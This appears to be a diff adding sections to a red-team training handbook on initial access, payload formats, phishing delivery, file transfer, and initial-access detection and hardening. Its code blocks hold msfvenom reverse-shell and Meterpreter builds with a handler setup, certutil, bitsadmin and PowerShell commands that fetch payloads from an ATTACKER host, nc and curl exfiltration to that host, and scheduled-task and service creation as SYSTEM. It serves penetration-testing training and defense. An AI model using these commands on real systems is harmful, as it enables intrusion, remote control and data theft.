@@ -201,9 +201,302 @@ File transfer and shell activity produce multiple artifacts: process creation wi
 
 ---
 
+## 7. Initial Access Taxonomy & Execution Chains
+
+Initial access is the bridge between reconnaissance and a reliable foothold. MITRE ATT&CK groups it into broad techniques—phishing, exploitation of public-facing applications, valid accounts, trusted relationship/supply chain, removable media, and drive-by compromise—but real engagements require mapping each **delivery vector** to a **user click**, **file format**, **execution primitive**, **network callback**, and **telemetry footprint**.
+
+| Vector | Preconditions | Common Artifacts / Tools | Primary Defensive Controls |
+|---|---|---|---|
+| Public-facing exploit | Unpatched service, weak config, exposed admin interface | Nmap/Nuclei/ExploitDB research, Metasploit, custom PoC | Patch/vuln management, WAF, exposure reduction, segmentation |
+| Valid accounts | Leaked/reused password, no MFA, purchased credential, default device account | Password spraying, credential stuffing (authorized), VPN/RDP/OWA/SSO | MFA, phishing-resistant FIDO2, conditional access, lockout monitoring |
+| Phishing / social engineering | Reachable email/chat/phone, user action | GoPhish, Evilginx, link/attachment pretexts, OAuth consent | Email gateway, DMARC/SPF/DKIM, link isolation, user reporting, MFA |
+| Supply chain / trusted relationship | Compromised or malicious third-party software/account | Vendor portal access, update channel, dependency confusion | Vendor risk management, code signing, software allow-lists, egress |
+| Removable media / physical | Physical access or authorized drop | USB HID/Mass storage, ISO/LNK | Endpoint DLP, USB blocking, locking, user awareness |
+| Web drive-by / watering hole | Compromised website or ad network | Browser exploit or social-engineering lure | Browser patching, isolation, ad-blocking, EDR |
+
+### Shell Decision Matrix
+
+Choose the shell type based on egress, interactivity, detection, and post-exploitation requirements:
+
+| Shell Type | When to Use | Trade-offs |
+|---|---|---|
+| Linux PTY reverse shell | Unix host with Python/socat available | Full TTY after stabilization; shell process visible to EDR |
+| Windows `cmd`/PowerShell reverse shell | Quick interactive check on Windows | Non-stable console, AMSI/logging visibility, language-mode constraints |
+| Bind shell | Target reachable from attacker, egress blocked | Requires inbound port open; easily discovered by scanners/firewall |
+| Staged payload | Small initial stager downloads main implant | Stager must retrieve stage; more network events and failure modes |
+| Stageless payload | Self-contained executable/DLL/shellcode/script | Larger artifact; fewer callbacks; content/signature scrutiny |
+| C2 beacon | Long-term operations, sleep/jitter, tasking queue | Needs infrastructure and stable egress; see Chapter 14/12 C2 tradecraft |
+| Web shell | Public web server with write+execute permission | Server logs, file integrity, EDR/WAF/webshell scans; language-specific syntax |
+
+### Native Windows Execution Primitives
+
+Useful for execution through C2, post-exploitation, or approved lab scenarios. Each primitive leaves distinct telemetry:
+
+```cmd
+:: Direct command/script hosts
+cmd /c whoami /all
+powershell -NoProfile -NonInteractive -Command "Get-Process | Select-Object -First 5"
+cscript //nologo C:\ProgramData\script.vbs
+wscript //nologo C:\ProgramData\script.js
+mshta C:\ProgramData\file.hta
+
+:: Scheduled task (local)
+schtasks /create /tn "TaskName" /tr "cmd /c whoami > C:\ProgramData\out.txt" /sc once /st 23:59 /ru SYSTEM
+schtasks /query /tn "TaskName" /v /fo LIST
+schtasks /run /tn "TaskName"
+schtasks /delete /tn "TaskName" /f
+
+:: Service creation (requires admin/SYSTEM)
+sc create "SvcName" binPath= "cmd /c whoami > C:\ProgramData\out.txt" start= demand
+sc start "SvcName"
+sc delete "SvcName"
+
+:: WMI process creation
+wmic process call create "cmd /c whoami > C:\ProgramData\out.txt"
+
+:: PowerShell WMI/CIM
+Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{ CommandLine = 'cmd /c whoami' }
+```
+
+On Linux, execution primitives include shell scripts, ELF binaries, `systemd` services/timers, cron, `at`, shared library injection, webshells, and interpreter one-liners. Prefer minimal, auditable execution in labs and document every artifact for cleanup.
+
+---
+
+## 8. Payload Formats, Builders & Delivery Tradecraft
+
+### Payload Format Matrix
+
+| Platform | Formats | Typical Use / Caveat |
+|---|---|---|
+| Windows | `.exe`, `.dll`, `.msi`, `.lnk`, `.hta`, `.wsf`, `.js`, `.vbs`, `.chm`, `.iso/.img`, `.vhd`, `.one`, `.docm/.xlsm`, `.xll`, `.ps1`, `.py`, `.bat/.cmd`, `.scr`, `.cpl` | Different execution policy/zone/MOTW behavior; modern Office blocks macros from internet by default; EDR inspects loaders and memory |
+| Linux | ELF, shell/Python/Perl/PHP scripts, crontab, systemd unit, shared library `.so` | Architecture and glibc compatibility matter; static linking improves portability |
+| Cross-platform | Shellcode (raw/C/hex), PowerShell, .NET assembly, JScript/VBScript, Java JAR, WebAssembly | Loaders decode/allocate/execute; EDR focuses on allocation and execution APIs |
+| Web | `.php`, `.jsp`, `.jspx`, `.asp/.aspx`, `.ashx`, `.asmx`, `.war` | Web shell execution depends on server stack and handler mappings |
+
+### Generating Test Payloads with Metasploit
+
+These commands are for isolated authorized labs and payload-development training. Encoders (`-e`, `-i`) alter bytes/signatures but are **not** a guarantee of EDR evasion; don't rely on them for modern defenses.
+
+```bash
+# Linux reverse shell / Meterpreter (staged and stageless)
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f elf -o shell.elf
+msfvenom -p linux/x64/meterpreter_reverse_https LHOST=<IP> LPORT=443 -f elf -o meter_https.elf
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f elf -o meter_staged.elf
+
+# Windows reverse shell / Meterpreter
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<IP> LPORT=4444 -f exe -o shell.exe
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<IP> LPORT=443 -f dll -o agent.dll
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f msi -o package.msi
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<IP> LPORT=443 -f psh-reflection -o payload.ps1
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<IP> LPORT=4444 -f c -o payload.c
+msfvenom -p windows/x64/exec CMD='calc.exe' -f raw -o test.bin
+
+# List payloads and inspect options
+msfvenom -l payloads | grep -E 'windows/x64|linux/x64'
+msfvenom -p windows/x64/meterpreter/reverse_https --list-options
+```
+
+Start the matching handler before triggering any payload:
+
+```text
+msfconsole -q
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST <ATTACKER_IP>
+set LPORT 443
+set ExitOnSession false
+# For HTTPS, optionally configure a trusted cert:
+# set HandlerSSLCert /path/to/cert.pem
+# set StagerVerifySSLCert true
+exploit -j -z
+```
+
+### Custom Loaders and Compilation Options
+
+Modern tradecraft separates **shellcode** from **loader** to control metadata, strings, imports, and execution behavior. Common authorized lab tools include `Donut` (generate positional shellcode from .NET assemblies/PE files), `sRDI` (convert DLL to shellcode), `pe_to_shellcode`, `ShellcodeWrapper`, and custom C/C++/Rust/Nim/Go loaders. Example build commands (verify tool flags against current docs):
+
+```bash
+# Cross-compile a minimal Windows loader (MinGW-w64)
+x86_64-w64-mingw32-gcc -O2 loader.c -o loader.exe -lws2_32 -lntdll
+strip loader.exe
+
+# C#/.NET compilation on Windows
+csc.exe /nologo /target:exe /out:loader.exe loader.cs
+dotnet publish -c Release -r win-x64 --self-contained true -p:PublishSingleFile=true
+
+# Go Windows binary (example cross-compile from Linux)
+GOOS=windows GOARCH=amd64 go build -ldflags="-s -w" -o loader.exe main.go
+
+# Rust cross-compile (example target installed via rustup)
+rustup target add x86_64-pc-windows-gnu
+cargo build --release --target x86_64-pc-windows-gnu
+
+# Check PE metadata / strings
+file loader.exe
+strings -n 6 loader.exe | head -40
+```
+
+**Processor architecture matters:** `x86_64`/`amd64` payloads won't run on 32-bit-only hosts, and some Windows processes are 32-bit (`WOW64`). Check target architecture before selecting payloads. Also watch for **Mark-of-the-Web (MOTW)**, attachment policies, application allow-listing, and EDR/user-mode hooks; chapter 11 covers evasion mechanics and their detection.
+
+### Delivery Formats and Chain Examples
+
+- **LNK:** `.lnk` can invoke `powershell`, `cmd`, `mshta`, or a downloaded executable; modern Windows may show warning zones. Always test in a representative lab image.
+- **MSI:** `msiexec /i package.msi /qn` runs as the invoking user or SYSTEM if installed by a privileged service; custom actions can launch payloads. Enumerate installed MSI policies and patched MSI handlers.
+- **ISO/VHD:** mounting an image can bypass some earlier MOTW/ZIP restrictions because inside files may not inherit MOTW; Windows 11 22H2+ attaches MOTW to ISO/VHD files themselves. Test on current builds.
+- **Office macro / XLL:** `docm`, `xlsm`, `xlam`, `xll`; Microsoft now blocks internet-sourced VBA macros by default in many channels, but MOTW bypasses and alternate formats remain areas to test only in authorized labs.
+- **OneNote `.one`:** embedded scripts/attachments; modern OneNote/Office policies may block or warn. Do not assume execution.
+- **HTML smuggling:** JavaScript builds and downloads a payload client-side as a Blob, which can evade email attachment filters but still creates network/file telemetry.
+- **PowerShell `.ps1` / LNK / `.hta`:** often combine download-and-execute chains. AppLocker/WDAC/Constrained Language Mode and AMSI are relevant controls.
+
+---
+
+## 9. Phishing, Email & Web Delivery (Delivery Layer)
+
+Full social-engineering methodology, pretexting, and GoPhish/Evilginx operations are covered in Chapter 13. For initial-access planning, remember that phishing is an **end-to-end delivery chain**, not just “send an email”:
+
+```text
+Recon (names, roles, email format, vendor relationships)
+   -> Infrastructure (domain/SMTP/TLS/lures, allow-list checks)
+   -> Pretext & template (urgency, authority, believable workflow)
+   -> Delivery (link, attachment, QR code, OAuth consent, callback)
+   -> Landing / credential or session capture (if in RoE)
+   -> Execution / MFA bypass / session reuse
+   -> Telemetry & reporting
+```
+
+### SMTP and Mail Security Testing Basics
+
+```bash
+# Inspect SPF / DKIM / DMARC and MX records
+dig TXT example.com +short
+dig TXT _dmarc.example.com +short
+dig TXT default._domainkey.example.com +short
+dig MX example.com +short
+
+# Send a controlled test message via an authorized SMTP server
+swaks --to test-user@example.test --from redteam@example.test \
+  --server mail.example.test --helo redteam.example.test --auth LOGIN \
+  --auth-user redteam@example.test --auth-password '<PASSWORD>' \
+  --header "Subject: Authorized security test" --body "Ignore - internal test"
+
+# Check whether a mail server offers STARTTLS and auth mechanisms
+openssl s_client -starttls smtp -connect mail.example.test:587 -servername mail.example.test
+nmap -p25,465,587,993,995 --script smtp-commands,smtp-open-relay,smtp-enum-users,ssl-enum-ciphers <MAIL_IP>
+```
+
+Verify SPF (`v=spf1`), DKIM keys, DMARC (`p=none|quarantine|reject`, `rua`, `pct`), and whether external relay is allowed. A missing DMARC reject policy is a finding, but actual spoofing depends on receiver filtering and engagement authorization. Misconfigured SMTP relays, catch-all mailboxes, and exposed webmail remain common entry points.
+
+### Credential/Session Landing Pages (High-Level)
+
+Tools such as GoPhish (campaign management, SMTP profiles, landing pages, tracking), Evilginx (reverse-proxy phishing with session-cookie capture for MFA bypass), and custom reverse proxies are used in authorized adversary emulation to test MFA and session controls. They require careful domain/TLS setup, RoE approval for credential/session capture, secure storage, and immediate credential revocation/cleanup after testing. Do not collect real user passwords outside the approved scope; use consent and a clear reporting protocol.
+
+---
+
+## 10. File Transfer Cookbook for Restricted Environments
+
+### Egress Check First
+
+Before moving tools, determine which protocols actually leave the target:
+
+```bash
+# Linux egress probes (authorized lab/target)
+curl -sS -m 5 https://ifconfig.me/ip || true
+curl -sS -m 5 -I https://target-c2.example/ || true
+timeout 5 bash -c 'cat < /dev/null > /dev/tcp/169.254.169.254/80' && echo "metadata reachable"
+getent hosts example.com
+# Check proxy env & system settings
+env | grep -i proxy
+```
+
+```cmd
+:: Windows egress and proxy discovery
+curl.exe -s -m 5 https://ifconfig.me/ip
+$env:HTTP_PROXY; $env:HTTPS_PROXY; $env:NO_PROXY
+netsh winhttp show proxy
+Get-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet Settings'
+```
+
+Design transfers around **allowed egress** (often HTTPS/443 through a proxy, sometimes DNS or SMB internally), not around what is convenient. Prefer encrypted channels (HTTPS, SMB over authorized tunnel, SSH/SCP) and verify integrity with SHA-256.
+
+### Transfer Methods Reference
+
+| Source → Target | Method | Command Pattern |
+|---|---|---|
+| Attacker HTTP → Linux | `wget`/`curl` | `curl -fsSL http://ATTACKER/tool -o /tmp/tool && chmod +x /tmp/tool` |
+| Attacker HTTP → Windows | `curl.exe`/`certutil`/PowerShell | `certutil -urlcache -split -f http://ATTACKER/tool.exe C:\Temp\tool.exe` |
+| Windows → Attacker HTTP | PowerShell/curl upload | `curl.exe -X POST --data-binary @file.zip http://ATTACKER:8080/upload` |
+| Linux → Attacker | `curl`/`nc`/`socat` | `tar czf - /path | nc ATTACKER 9001` or `curl -T file http://ATTACKER/upload` |
+| Windows → Attacker | SMB share or PowerShell | `copy C:\loot\file.zip \\ATTACKER\share\`; `Invoke-WebRequest -Method Put -InFile file.zip -Uri http://ATTACKER/upload` |
+| Attacker → Windows internal share | `impacket-smbserver` | `impacket-smbserver share /tmp/share -smb2support -username user -password 'Pass!'` then `copy \\ATTACKER\share\tool.exe .` |
+| Windows internal → Attacker | WebDAV/UNC, BITS, certutil | Observe outbound SMB/WebDAV/firewall rules; encrypt sensitive packages |
+| Any → Any (interactive) | Base64 copy/paste | `base64 -w0 file` on source; decode with `base64 -d > file` |
+| Covert/slow egress | DNS/HTTPS chunking | Encode chunks, rate-limit, verify hashes, respect RoE and DLP controls |
+
+### Practical Windows Download/Execute Chains
+
+```cmd
+:: LOLBAS/LOLBIN transfer primitives (authorized labs)
+certutil -urlcache -split -f http://ATTACKER/payload.exe C:\Windows\Temp\payload.exe
+bitsadmin /transfer job /download /priority normal http://ATTACKER/payload.exe C:\Windows\Temp\payload.exe
+curl.exe -sSL http://ATTACKER/payload.exe -o C:\Windows\Temp\payload.exe
+powershell -NoProfile -ExecutionPolicy Bypass -Command "Invoke-WebRequest http://ATTACKER/payload.exe -OutFile C:\Windows\Temp\payload.exe"
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$wc = New-Object Net.WebClient; $wc.DownloadFile('http://ATTACKER/payload.exe','C:\Windows\Temp\payload.exe')"
+expand -F:* C:\Windows\Temp\archive.zip C:\Windows\Temp\out\
+```
+
+Validate size and hash after transfer:
+
+```bash
+sha256sum tool
+```
+
+```cmd
+certutil -hashfile C:\Temp\tool.exe SHA256
+Get-FileHash C:\Temp\tool.exe -Algorithm SHA256
+```
+
+### Transfer OPSEC and Cleanup
+
+- Use unique, harmless-looking filenames inside approved directories; avoid staging sensitive tools in world-writable roots (`C:\Windows\Temp` is noisy and often monitored).
+- Remove downloaded files and archives after use; record every path, timestamp, and hash for cleanup. Keep a cleanup manifest.
+- Avoid leaking data through third-party public services. Use dedicated infrastructure and encryption at rest for exfiltrated evidence.
+- Large transfers may trigger DLP/UEBA; throttle bandwidth, use chunking within RoE, and verify before/after hashes.
+- DNS tunneling, ICMP tunneling, and steganography can work in restricted networks but are slow, detectable, and sometimes discouraged by RoE; see Chapter 08 for tunnels and `dnscat2`/`iodine`/`ptunnel-ng`.
+
+---
+
+## 11. Initial Access Telemetry, Detection & Hardening
+
+| Stage | Telemetry Source | Example Signals |
+|---|---|---|
+| Email delivery | Mail gateway, Exchange, Microsoft 365 audit | New/suspicious domain, SPF/DKIM/DMARC failures, URL clicks, attachment sandbox detonation, bulk recipient patterns |
+| Credential capture | IdP/SSO, VPN, OWA, web proxy | Impossible travel, new country/ASN, MFA fatigue, unusual user-agent, failed login bursts, successful login from proxy/VPS |
+| Payload transfer | Proxy, firewall, DNS, Sysmon Event ID 3/22, Zeek | `certutil`/`bitsadmin` network connection, direct IP URL, uncommon port, SMB/WebDAV egress, large downloads from new domains |
+| Execution | Sysmon 1/2/7/8/10/11/12-14, PowerShell 4104/4103, AMSI | `mshta` spawning PowerShell, `powershell` encoded command, Office child process, `regsvr32` network path, service creation, scheduled task creation |
+| Persistence | Windows Security 4688/4698/4720/7045, Linux auditd/systemd | New service/task, account creation, registry Run key, SSH key modification, cron/systemd changes |
+| Post-exploitation | EDR, Defender/Sentinel, Zeek, NetFlow | LSASS access, process injection, credential dumping, SMB scanning, tunnel/DNS tunneling, unusual Kerberos activity |
+
+**Hardening priorities that actually break common chains:** phishing-resistant MFA, external sender banners plus DMARC enforcement, attachment/URL sandboxing and deny-by-default macros, block ISO/IMG/VHD/HTA/LNK from untrusted zones where operationally feasible, application allow-listing/WDAC, PowerShell script-block logging and Constrained Language Mode, egress allow-listing/proxy inspection, Tier-0 admin separation, and user reporting drills. Not every control is deployable everywhere—prioritize by likely delivery path and business risk.
+
+---
+
+## 12. File-Transfer & Execution Lab Exercises
+
+1. Obtain a PTY on a Linux lab VM with only Python, then without Python using `script` or `socat`; document every telemetry artifact.
+2. Download a harmless test binary over HTTP using `certutil`, `bitsadmin`, `curl.exe`, and PowerShell; compare Sysmon/proxy/firewall events.
+3. Build a benign Windows `.exe`/`.dll`/`.msi`/`.ps1` with a simple callback in an isolated lab; verify architecture, hash, and cleanup.
+4. Exfiltrate a dummy encrypted file over HTTPS POST and SMB; verify firewall egress rules and cleanup.
+5. Create and remove a scheduled task, service, and Run key on a lab VM; capture Event IDs and write detection rules.
+
+---
+
 ## References
 
 - LOLBAS Project — [Living Off The Land Binaries, Scripts and Libraries](https://lolbas-project.github.io/)
 - GTFOBins — [Unix Binaries Security Bypass Catalog](https://gtfobins.github.io/)
 - Microsoft Learn — [Sysmon](https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon)
 - MITRE ATT&CK — [T1105: Ingress Tool Transfer](https://attack.mitre.org/techniques/T1105/) & [T1059: Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059/)
+- MITRE ATT&CK — [T1566: Phishing](https://attack.mitre.org/techniques/T1566/) & [T1190: Exploit Public-Facing Application](https://attack.mitre.org/techniques/T1190/)
+- Microsoft Learn — [Application Control / WDAC](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/windows-defender-application-control/wdac)
+- Microsoft Learn — [PowerShell Script Block Logging](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows)
+- PortSwigger — [Web Security Academy](https://portswigger.net/web-security) (authorized labs for web delivery validation)
